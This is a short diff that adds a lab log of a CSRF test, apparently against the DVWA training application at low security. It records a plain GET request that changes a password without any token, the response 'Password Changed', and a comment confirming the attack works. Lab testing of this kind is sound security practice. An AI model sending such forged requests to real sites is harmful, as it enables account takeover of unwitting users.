@@ -1,0 +1,6 @@
+# CSRF: change the password via a plain GET (set to the same value, so nothing changes)
+# level=low  2026-12-20 03:54:29 +0500
+$ GET /vulnerabilities/csrf/?password_new=***&password_conf=***&Change=Change
+
+Password Changed.
+# ("Password Changed" with no token required = CSRF works)
